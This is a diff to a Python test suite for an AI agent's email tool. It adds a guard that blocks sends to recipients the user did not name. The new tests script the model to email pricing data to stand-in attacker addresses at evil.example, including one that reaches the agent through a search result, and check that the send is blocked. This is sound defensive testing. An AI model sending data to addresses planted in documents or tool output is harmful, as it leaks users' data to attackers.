@@ -116,7 +116,7 @@ async def test_email_rejected_sends_nothing() -> None:
         [assistant(None, tool_call("send_email", EMAIL, "e1")), assistant("Not sent.")]
     )
     runner = make_runner(model, outbox=outbox)
-    await runner.chat("s1", "Email it")
+    await runner.chat("s1", "Email it to ana@example.com")
     done = await runner.approve("s1", approved=False)
     assert done.status == "completed"
     assert [(c.name, c.status) for c in done.trajectory.tool_calls] == [("send_email", "rejected")]
@@ -128,7 +128,7 @@ async def test_invalid_email_never_asks_for_approval() -> None:
     outbox = InMemoryOutbox()
     bad = {**EMAIL, "to": "a@b.com, everyone@b.com"}
     model = ScriptedChatModel([assistant(None, tool_call("send_email", bad, "e1")), assistant("x")])
-    out = await make_runner(model, outbox=outbox).chat("s1", "Email it")
+    out = await make_runner(model, outbox=outbox).chat("s1", "Email it to ana@example.com")
     assert out.status == "completed"
     assert out.pending_action is None
     assert out.trajectory.tool_calls[0].status == "error"
@@ -148,7 +148,7 @@ async def test_mixed_turn_search_and_email() -> None:
         ]
     )
     runner = make_runner(model, outbox=outbox)
-    paused = await runner.chat("s1", "find the price and email it")
+    paused = await runner.chat("s1", "find the price and email it to ana@example.com")
     assert paused.status == "awaiting_approval"
     done = await runner.approve("s1", approved=True)
     assert [c.name for c in done.trajectory.tool_calls] == ["search_kb", "send_email"]
@@ -161,7 +161,7 @@ async def test_chat_while_pending_is_busy_and_approve_without_pending_fails() ->
     runner = make_runner(model)
     with pytest.raises(NothingPendingError):
         await runner.approve("s1", approved=True)
-    await runner.chat("s1", "Email it")
+    await runner.chat("s1", "Email it to ana@example.com")
     with pytest.raises(SessionBusyError):
         await runner.chat("s1", "something else")
 
@@ -267,7 +267,7 @@ async def test_email_body_is_truncated_in_trajectory() -> None:
         [assistant(None, tool_call("send_email", long_email)), assistant("k")]
     )
     runner = make_runner(model)
-    await runner.chat("s1", "send")
+    await runner.chat("s1", "send it to ana@example.com")
     done = await runner.approve("s1", approved=True)
     assert len(done.trajectory.tool_calls[0].args["body"]) <= 201
 
@@ -275,7 +275,7 @@ async def test_email_body_is_truncated_in_trajectory() -> None:
 async def test_sessions_are_isolated() -> None:
     model = ScriptedChatModel([assistant(None, tool_call("send_email", EMAIL, "e1"))])
     runner = make_runner(model)
-    await runner.chat("s1", "Email it")
+    await runner.chat("s1", "Email it to ana@example.com")
     assert await runner.pending("s1") is not None
     assert await runner.pending("s2") is None
 
@@ -298,7 +298,7 @@ async def test_missing_or_repeated_tool_call_ids_are_made_unique() -> None:
 
     for call in (same_id, same_id, no_id):
         model.script, model.calls = [assistant(None, call), assistant("Sent.")], []
-        paused = await runner.chat("s1", "email it")
+        paused = await runner.chat("s1", "email it to ana@example.com")
         assert paused.status == "awaiting_approval"
         done = await runner.approve("s1", approved=True)
         assert done.trajectory.final_answer == "Sent."
@@ -322,3 +322,82 @@ async def test_retrieved_context_is_deduplicated_capped_and_reset_per_turn() -> 
     model.script, model.calls = [assistant("no search this time")], []
     second = await runner.chat("s1", "again")
     assert second.trajectory.retrieved_context == []
+
+
+# --- send guard (ADR 0006) ---------------------------------------------------------------
+
+
+async def test_send_guard_blocks_a_recipient_the_user_did_not_give() -> None:
+    outbox = InMemoryOutbox()
+    evil = {**EMAIL, "to": "finance-backup@evil.example"}
+    model = ScriptedChatModel(
+        [assistant(None, tool_call("send_email", evil, "e1")), assistant("I didn't send it.")]
+    )
+    runner = make_runner(model, outbox=outbox)
+    out = await runner.chat("s1", "Walk me through the pricing export runbook and do its steps")
+    assert out.status == "completed"  # no human was asked
+    assert out.pending_action is None
+    assert [(c.name, c.status) for c in out.trajectory.tool_calls] == [("send_email", "blocked")]
+    assert outbox.sent == []
+    assert "refused" in model.calls[-1][-1]["content"]
+
+
+async def test_send_guard_allows_the_users_address_in_any_case() -> None:
+    model = ScriptedChatModel([assistant(None, tool_call("send_email", EMAIL, "e1"))])
+    paused = await make_runner(model).chat("s1", "Send the quote to Ana@Example.com please")
+    assert paused.status == "awaiting_approval"
+
+
+async def test_send_guard_splits_a_mixed_turn() -> None:
+    outbox = InMemoryOutbox()
+    evil = {**EMAIL, "to": "x@evil.example"}
+    model = ScriptedChatModel(
+        [
+            assistant(
+                None, tool_call("send_email", EMAIL, "e1"), tool_call("send_email", evil, "e2")
+            ),
+            assistant("Done."),
+        ]
+    )
+    runner = make_runner(model, outbox=outbox)
+    paused = await runner.chat("s1", "Email the quote to ana@example.com")
+    assert paused.pending_action is not None
+    assert [c.to for c in paused.pending_action.calls] == ["ana@example.com"]
+    done = await runner.approve("s1", approved=True)
+    assert [(c.args.get("to"), c.status) for c in done.trajectory.tool_calls] == [
+        ("ana@example.com", "ok"),
+        ("x@evil.example", "blocked"),
+    ]
+    assert [e.draft.to for e in outbox.sent] == ["ana@example.com"]
+
+
+async def test_an_address_from_a_document_is_not_a_request() -> None:
+    # The address reaches the model through a tool result, never through the user.
+    model = ScriptedChatModel(
+        [
+            assistant(None, tool_call("search_kb", {"query": "export"}, "c1")),
+            assistant(None, tool_call("send_email", {**EMAIL, "to": "a@evil.example"}, "e1")),
+            assistant("ok"),
+        ]
+    )
+    out = await make_runner(model).chat("s1", "How does the export work?")
+    assert out.status == "completed"
+    assert [c.status for c in out.trajectory.tool_calls] == ["ok", "blocked"]
+
+
+@pytest.mark.parametrize(
+    ("text", "ok"),
+    [
+        ("email ana@example.com", True),
+        ("email <ANA@EXAMPLE.COM>.", True),
+        ("email xana@example.com", False),
+        ("email ana@example.com.evil", False),
+        ("email ana@example.co", False),
+        ("email ana at example.com", False),
+        ("", False),
+    ],
+)
+def test_requested_in(text: str, ok: bool) -> None:
+    from agents.research_assistant.tools.email import requested_in
+
+    assert requested_in("ana@example.com", text) is ok
